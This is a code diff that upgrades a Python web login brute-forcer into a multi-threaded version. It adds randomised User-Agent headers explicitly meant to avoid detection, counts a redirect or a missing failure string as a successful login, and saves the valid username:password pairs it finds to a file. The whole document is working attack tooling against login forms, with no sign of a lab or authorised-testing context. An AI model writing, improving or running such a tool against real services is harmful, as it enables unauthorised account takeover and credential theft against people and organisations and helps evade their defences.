@@ -1,44 +1,144 @@
 import requests
 import argparse
+import sys
+import random
+from concurrent.futures import ThreadPoolExecutor, as_completed
+from threading import Lock
+from tqdm import tqdm
 
-# CLI arguments
-parser = argparse.ArgumentParser(description="Web Login Bruteforcer")
-parser.add_argument("--url", required=True, help="Target login URL")
-parser.add_argument("--userlist", required=True, help="File with usernames")
-parser.add_argument("--passlist", required=True, help="File with passwords")
-parser.add_argument("--userfield", default="username", help="Username field name")
-parser.add_argument("--passfield", default="password", help="Password field name")
-parser.add_argument("--fail-string", default="Invalid", help="String that indicates login failure")
-parser.add_argument("--outfile", default="valid.txt", help="Output file for valid credentials")
-args = parser.parse_args()
+lock = Lock()  # Thread-safe output and file writing
 
-def bruteforce():
-    # reading logins and passwords from files
-    with open(args.userlist, "r") as uf, open(args.passlist, "r") as pf:
-        users = [u.strip() for u in uf]
-        passwords = [p.strip() for p in pf]
+USER_AGENTS = [
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Macintosh; Intel Mac OS X 10_15_7) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/17.0 Safari/605.1.15",
+    "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/119.0.0.0 Safari/537.36",
+    "Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:109.0) Gecko/20100101 Firefox/121.0",
+    "Mozilla/5.0 (iPhone; CPU iPhone OS 16_6 like Mac OS X) AppleWebKit/605.1.15 (KHTML, like Gecko) Version/16.6 Mobile/15E148 Safari/604.1"
+]
 
-    # iterating through all combinations
-    for user in users:
-        for pwd in passwords:
-            data = {args.userfield: user, args.passfield: pwd}
+def parse_args():
+    """Parse command line arguments"""
+    parser = argparse.ArgumentParser(description="🚀 Multi-threaded Web Login Bruteforcer")
+    parser.add_argument("--url", required=True, help="Target login URL")
+    parser.add_argument("--userlist", required=True, help="File with usernames")
+    parser.add_argument("--passlist", required=True, help="File with passwords")
+    parser.add_argument("--userfield", default="username", help="Username field name")
+    parser.add_argument("--passfield", default="password", help="Password field name")
+    parser.add_argument("--fail-string", default="Invalid", help="String indicating failed login")
+    parser.add_argument("--outfile", default="valid.txt", help="Output file for valid credentials")
+    parser.add_argument("--threads", type=int, default=5, help="Number of threads (default: 5)")
+    parser.add_argument("--delay", type=float, default=0, help="Delay between requests (seconds)")
+    parser.add_argument("--stop-on-first", action="store_true", help="Stop after first valid credential")
+    return parser.parse_args()
 
-            try:
-                # send a POST request to the login form
-                r = requests.post(args.url, data=data, timeout=5)
-            except requests.RequestException as e:
-                print(f"[!] Connection error: {e}")
-                continue
-
-            # check if the response contains a line indicating a failure
+def try_login(args, user, password, session, pbar):
+    """Test a single login/password pair"""
+    
+    # Random User-Agent to avoid detection
+    headers = {
+        "User-Agent": random.choice(USER_AGENTS),
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.5",
+        "Accept-Encoding": "gzip, deflate",
+        "Connection": "keep-alive",
+    }
+    
+    data = {args.userfield: user, args.passfield: password}
+    
+    try:
+        # Don't follow redirects automatically — we'll analyze them
+        r = session.post(args.url, data=data, headers=headers, timeout=10, allow_redirects=False)
+        
+        success = False
+        reason = ""
+        
+        # 1. Check for redirect
+        if r.status_code == 302:
+            success = True
+            reason = "302 Redirect"
+        elif r.status_code == 200:
+            # 2. Check if fail string is missing
             if args.fail_string not in r.text:
-                print(f"[+] Valid credentials found: {user}:{pwd}")
-                
-                with open(args.outfile, "a") as out:
-                    out.write(f"{user}:{pwd}\n")
-                return  # ends after finding the first successful pair
-            else:
-                print(f"[-] Failed: {user}:{pwd}")
+                success = True
+                reason = "No fail string in response"
+        
+        if success:
+            with lock:
+                print(f"\n[✅] SUCCESS! {user}:{password} [{reason}]")
+                # Save to output file
+                with open(args.outfile, "a", encoding="utf-8") as f:
+                    f.write(f"{user}:{password}\n")
+            return True, user, password, reason
+        else:
+            return False, user, password, None
+            
+    except Exception as e:
+        with lock:
+            print(f"\n[!] Error for {user}:{password} — {str(e)[:50]}")
+        return False, user, password, None
+    finally:
+        pbar.update(1)  # Update progress bar
+
+def main():
+    args = parse_args()
+    
+    print(f"[*] Loading wordlists...")
+    
+    # Read usernames
+    with open(args.userlist, "r", encoding="utf-8", errors="ignore") as f:
+        users = [line.strip() for line in f if line.strip()]
+    
+    # Read passwords
+    with open(args.passlist, "r", encoding="utf-8", errors="ignore") as f:
+        passwords = [line.strip() for line in f if line.strip()]
+    
+    print(f"[*] Usernames: {len(users)}, Passwords: {len(passwords)}")
+    print(f"[*] Total combinations: {len(users) * len(passwords)}")
+    print(f"[*] Threads: {args.threads}")
+    print(f"[*] Mode: {'Stop on first success' if args.stop_on_first else 'Collect all valid'}")
+    print("-" * 50)
+    
+    session = requests.Session()
+    total = len(users) * len(passwords)
+    found_creds = []
+    found_flag = False  # For stop-on-first mode
+    
+    # Progress bar
+    with tqdm(total=total, desc="🔄 Bruteforcing", unit="req", ncols=80) as pbar:
+        with ThreadPoolExecutor(max_workers=args.threads) as executor:
+            futures = []
+            
+            # Submit all tasks to thread pool
+            for user in users:
+                for password in passwords:
+                    if args.stop_on_first and found_flag:
+                        break
+                    futures.append(
+                        executor.submit(try_login, args, user, password, session, pbar)
+                    )
+                if args.stop_on_first and found_flag:
+                    break
+            
+            # Collect results
+            for future in as_completed(futures):
+                success, user, pwd, reason = future.result()
+                if success:
+                    found_creds.append(f"{user}:{pwd}")
+                    found_flag = True
+                    if args.stop_on_first:
+                        print("\n[*] Stopping due to --stop-on-first")
+                        # Cancel remaining tasks
+                        for f in futures:
+                            f.cancel()
+                        break
+    
+    print("-" * 50)
+    if found_creds:
+        print(f"[✅] Found credentials: {len(found_creds)}")
+        for cred in found_creds:
+            print(f"     {cred}")
+    else:
+        print("[❌] No credentials found")
 
 if __name__ == "__main__":
-    bruteforce()
+    main()
